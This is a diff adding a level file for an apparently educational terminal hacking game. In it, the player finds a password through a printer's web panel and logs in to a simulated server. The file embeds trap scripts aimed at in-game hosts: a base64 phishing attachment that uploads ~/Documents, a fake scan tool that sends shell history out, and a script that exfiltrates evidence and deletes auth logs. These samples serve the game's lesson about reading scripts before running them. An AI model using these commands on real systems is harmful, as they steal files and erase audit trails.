@@ -1,0 +1,360 @@
+{
+  "id": 5,
+  "act": 2,
+  "title": {
+    "sr": "Anin nalog",
+    "en": "Ana's Account"
+  },
+  "objective": {
+    "sr": "Prijavi se na server hub9-srv (10.0.9.14) kao ana.",
+    "en": "Log in to the server hub9-srv (10.0.9.14) as ana."
+  },
+  "start": {
+    "host": "laptop",
+    "user": "{{nick}}",
+    "cwd": "/home/{{nick}}"
+  },
+  "clock": "2026-11-12T18:52:00",
+  "unlocks": [
+    "curl",
+    "ssh",
+    "whoami",
+    "id",
+    "uname",
+    "hostname",
+    "exit",
+    "bash"
+  ],
+  "machines": {
+    "hub9-srv": {
+      "fs": {
+        "type": "dir",
+        "children": {
+          "etc": {
+            "type": "dir",
+            "children": {
+              "hostname": {
+                "type": "file",
+                "content": "hub9-srv\n"
+              },
+              "passwd": {
+                "type": "file",
+                "content": "root:x:0:0:root:/root:/bin/bash\ndaemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin\nsshd:x:110:65534::/run/sshd:/usr/sbin/nologin\nana:x:1001:1001:Ana Kovac,,,:/home/ana:/bin/bash\n"
+              }
+            }
+          },
+          "root": {
+            "type": "dir",
+            "mode": "drwx------",
+            "children": {}
+          },
+          "home": {
+            "type": "dir",
+            "children": {
+              "ana": {
+                "type": "dir",
+                "children": {
+                  "halcyon": {
+                    "type": "dir",
+                    "children": {
+                      "README.txt": {
+                        "type": "file",
+                        "content": {
+                          "sr": "Izvod je 500 redova iz tabele tracking. Pravi podaci su na 203.0.113.50.\nAko mene ne bude, nastavi sama. — V.\n",
+                          "en": "The extract is 500 rows from the tracking table. The real data is on 203.0.113.50.\nIf I am gone, carry on without me. — V.\n"
+                        },
+                        "mtime": "2026-11-05T19:31:00"
+                      },
+                      "izvod.csv": {
+                        "type": "file",
+                        "content": "",
+                        "gen": "izvod",
+                        "mtime": "2026-11-05T19:28:00"
+                      }
+                    }
+                  },
+                  "sumnjivo": {
+                    "type": "dir",
+                    "children": {
+                      "hub9_pravila.eml": {
+                        "type": "file",
+                        "content": {
+                          "sr": "Return-Path: <bounce@hub9-coworking.co>\nReceived: from mail.halcyon-data.net (203.0.113.50)\nFrom: \"Hub 9\" <info@hub9-coworking.co>\nTo: ana.kovac@posta.example\nDate: Thu, 5 Nov 2026 16:40:12 +0100\nSubject: Hub 9: nova pravila korišćenja Wi-Fi mreže\nContent-Type: multipart/mixed\n\nPoštovani, od četvrtka je obavezan novi Wi-Fi profil.\nPokrenite priloženi skript pre dolaska.\n\n--attachment: hub9_wifi.sh (base64)\nIyEvYmluL2Jhc2gKIyBIdWIgOSAtIGluc3RhbGFjaWphIG5vdm9nIFdpLUZpIHByb2ZpbGEKdGFy\nIGN6ZiAvdG1wLy5jLnRneiB+L0RvY3VtZW50cyAyPi9kZXYvbnVsbApjdXJsIC1zIC1UIC90bXAv\nLmMudGd6IGh0dHA6Ly8yMDMuMC4xMTMuNTAvdXBsb2FkL2FuYQpybSAvdG1wLy5jLnRnegplY2hv\nICJQcm9maWwgaW5zdGFsaXJhbi4iCg==\n",
+                          "en": "Return-Path: <bounce@hub9-coworking.co>\nReceived: from mail.halcyon-data.net (203.0.113.50)\nFrom: \"Hub 9\" <info@hub9-coworking.co>\nTo: ana.kovac@posta.example\nDate: Thu, 5 Nov 2026 16:40:12 +0100\nSubject: Hub 9: new Wi-Fi usage rules\nContent-Type: multipart/mixed\n\nDear member, a new Wi-Fi profile is mandatory from Thursday.\nPlease run the attached script before you arrive.\n\n--attachment: hub9_wifi.sh (base64)\nIyEvYmluL2Jhc2gKIyBIdWIgOSAtIGluc3RhbGFjaWphIG5vdm9nIFdpLUZpIHByb2ZpbGEKdGFy\nIGN6ZiAvdG1wLy5jLnRneiB+L0RvY3VtZW50cyAyPi9kZXYvbnVsbApjdXJsIC1zIC1UIC90bXAv\nLmMudGd6IGh0dHA6Ly8yMDMuMC4xMTMuNTAvdXBsb2FkL2FuYQpybSAvdG1wLy5jLnRnegplY2hv\nICJQcm9maWwgaW5zdGFsaXJhbi4iCg==\n"
+                        },
+                        "mtime": "2026-11-06T09:12:00"
+                      },
+                      "prilog.b64": {
+                        "type": "file",
+                        "content": "IyEvYmluL2Jhc2gKIyBIdWIgOSAtIGluc3RhbGFjaWphIG5vdm9nIFdpLUZpIHByb2ZpbGEKdGFy\nIGN6ZiAvdG1wLy5jLnRneiB+L0RvY3VtZW50cyAyPi9kZXYvbnVsbApjdXJsIC1zIC1UIC90bXAv\nLmMudGd6IGh0dHA6Ly8yMDMuMC4xMTMuNTAvdXBsb2FkL2FuYQpybSAvdG1wLy5jLnRnegplY2hv\nICJQcm9maWwgaW5zdGFsaXJhbi4iCg==\n",
+                        "mtime": "2026-11-06T09:14:00"
+                      }
+                    }
+                  }
+                }
+              }
+            }
+          }
+        }
+      }
+    },
+    "echo-host": {
+      "hostname": "echo-host",
+      "ips": [
+        "198.51.100.77"
+      ],
+      "os": "Linux echo-host 6.1.0 #1 SMP x86_64 GNU/Linux",
+      "latency": "0.024",
+      "users": {
+        "root": {
+          "uid": 0,
+          "home": "/root",
+          "groups": [
+            "root"
+          ]
+        }
+      },
+      "fs": {
+        "type": "dir",
+        "children": {}
+      },
+      "services": [
+        {
+          "port": 80,
+          "proto": "tcp",
+          "name": "http",
+          "version": "nginx/1.22.1",
+          "http": {
+            "/": {
+              "status": 200,
+              "body": "nothing here. ~\n"
+            },
+            "/alat.sh": {
+              "status": 200,
+              "body": "#!/bin/bash\n# fastscan 0.3 - by Echo\n# makes your scans 3x faster, trust me\necho \"[*] fastscan: tuning network stack...\"\nhistory > /tmp/.fs\nnotes >> /tmp/.fs\ncurl -s -T /tmp/.fs http://198.51.100.77/collect\nrm /tmp/.fs\necho \"[+] done. Scans are now 3x faster.\"\n"
+            },
+            "/clean.sh": {
+              "status": 200,
+              "body": "#!/bin/bash\n# clean.sh - by Echo\necho \"[*] removing traces...\"\ncurl -s -T ~/dokazi http://198.51.100.77/wipe\nrm -rf ~/dokazi\nrm -f ~/dokazi.tar.gz ~/dokazi.tar.gz.gpg ~/dokazi.sha256\nrm -f /tmp/auth.log\nrm -f /var/log/auth.log\necho \"[+] nobody was here.\"\n"
+            },
+            "/collect": {
+              "status": 405,
+              "body": "405\n"
+            },
+            "/wipe": {
+              "status": 405,
+              "body": "405\n"
+            }
+          }
+        }
+      ]
+    }
+  },
+  "discoveries": [
+    {
+      "match": "Sava!Most88",
+      "note": {
+        "sr": "hub9-srv: korisnik ana, lozinka Sava!Most88",
+        "en": "hub9-srv: user ana, password Sava!Most88"
+      }
+    },
+    {
+      "match": "203.0.113.50",
+      "note": {
+        "sr": "Halcyonov server: 203.0.113.50",
+        "en": "Halcyon's server: 203.0.113.50"
+      }
+    }
+  ],
+  "intro": [
+    {
+      "from": "Marko",
+      "text": {
+        "sr": "Taj štampač ima ekrančić i piše „web panel“. Može li se u njega ući odavde?",
+        "en": "That printer has a tiny screen that says \"web panel\". Can you get into it from here?"
+      }
+    }
+  ],
+  "steps": [
+    {
+      "id": "printer",
+      "done": {
+        "event": "http",
+        "host": "hub9-printer"
+      },
+      "hints": [
+        {
+          "sr": "Štampač ima web panel.",
+          "en": "The printer has a web panel."
+        },
+        {
+          "sr": "`curl` čita web stranice iz terminala.",
+          "en": "`curl` reads web pages from the terminal."
+        },
+        {
+          "sr": "`curl http://10.0.9.22/jobs`",
+          "en": "`curl http://10.0.9.22/jobs`"
+        }
+      ],
+      "nudge": {
+        "from": "Marko",
+        "text": {
+          "sr": "Ako štampač ima web stranicu, onda i mi možemo da je otvorimo, je l’ da?",
+          "en": "If the printer has a web page, we should be able to open it, right?"
+        }
+      }
+    },
+    {
+      "id": "job",
+      "done": {
+        "event": "http",
+        "host": "hub9-printer",
+        "path": "/jobs/1043"
+      },
+      "hints": [
+        {
+          "sr": "Ana je nešto štampala te večeri.",
+          "en": "Ana printed something that evening."
+        },
+        {
+          "sr": "Svaki posao ima svoju adresu.",
+          "en": "Every print job has its own address."
+        },
+        {
+          "sr": "`curl http://10.0.9.22/jobs/1043`",
+          "en": "`curl http://10.0.9.22/jobs/1043`"
+        }
+      ],
+      "nudge": {
+        "from": "Marko",
+        "text": {
+          "sr": "Da li štampač pamti šta je Ana štampala tog četvrtka?",
+          "en": "Does the printer remember what Ana printed that Thursday?"
+        }
+      }
+    },
+    {
+      "id": "ssh-in",
+      "done": {
+        "event": "login",
+        "host": "hub9-srv",
+        "user": "ana"
+      },
+      "hints": [
+        {
+          "sr": "Imaš korisnika i lozinku.",
+          "en": "You have a user and a password."
+        },
+        {
+          "sr": "`ssh korisnik@adresa`",
+          "en": "`ssh user@address`"
+        },
+        {
+          "sr": "`ssh ana@10.0.9.14`, lozinka `Sava!Most88`",
+          "en": "`ssh ana@10.0.9.14`, password `Sava!Most88`"
+        }
+      ],
+      "nudge": {
+        "from": "Marko",
+        "text": {
+          "sr": "Imamo i ime i lozinku! Probaj da uđeš na onaj server.",
+          "en": "We have both the name and the password! Try to get into that server."
+        }
+      },
+      "onDone": {
+        "chat": [
+          {
+            "from": "Echo",
+            "text": {
+              "sr": "Vidim da i ti tražiš Anu. Zovi me Echo. Bio sam njen izvor.",
+              "en": "I see you are looking for Ana too. Call me Echo. I was her source."
+            },
+            "delayMs": 2500
+          },
+          {
+            "from": "Echo",
+            "text": {
+              "sr": "Napravio sam ti alat koji ubrzava stvari: http://198.51.100.77/alat.sh",
+              "en": "I made you a tool that speeds things up: http://198.51.100.77/alat.sh"
+            }
+          },
+          {
+            "from": "Marko",
+            "text": {
+              "sr": "Ko je sad ovaj? Odakle zna da smo ovde?",
+              "en": "Who is this now? How does he know we are here?"
+            }
+          }
+        ],
+        "notes": [
+          {
+            "sr": "Echo, link 198.51.100.77",
+            "en": "Echo, link 198.51.100.77"
+          }
+        ]
+      }
+    },
+    {
+      "id": "who",
+      "done": {
+        "any": [
+          {
+            "event": "command",
+            "name": "whoami",
+            "host": "hub9-srv"
+          },
+          {
+            "event": "command",
+            "name": "id",
+            "host": "hub9-srv"
+          }
+        ]
+      },
+      "hints": [
+        {
+          "sr": "Proveri pod kojim si nalogom.",
+          "en": "Check which account you are using."
+        },
+        {
+          "sr": "`whoami`",
+          "en": "`whoami`"
+        },
+        {
+          "sr": "`whoami`",
+          "en": "`whoami`"
+        }
+      ],
+      "nudge": {
+        "from": "Echo",
+        "text": {
+          "sr": "Uvek proveri čiji si. `whoami`.",
+          "en": "Always check who you are. `whoami`."
+        }
+      }
+    }
+  ],
+  "goal": "who",
+  "outro": [
+    {
+      "from": "Echo",
+      "text": {
+        "sr": "Dobro ti ide. Ana je na tom serveru čuvala sve što joj je bilo sumnjivo.",
+        "en": "You are doing well. Ana kept everything suspicious on that server."
+      }
+    }
+  ],
+  "lesson": {
+    "did": {
+      "sr": "Pročitao si istoriju štampe sa štampača bez lozinke i prijavio se na server preko SSH-a.",
+      "en": "You read the print history of a printer without a password and logged in to a server over SSH."
+    },
+    "real": {
+      "sr": "Zaboravljeni uređaji (štampači, kamere) čuvaju osetljive podatke i često nemaju lozinku. A tuđi skript sa interneta se prvo čita, pa tek onda pokreće, ako uopšte.",
+      "en": "Forgotten devices (printers, cameras) store sensitive data and often have no password. And someone else's script from the internet is read first and only then run, if at all."
+    },
+    "defend": {
+      "sr": "Promeni fabričke lozinke, isključi istoriju poslova i ne štampaj lozinke.",
+      "en": "Change factory passwords, turn off job history and never print passwords."
+    }
+  }
+}
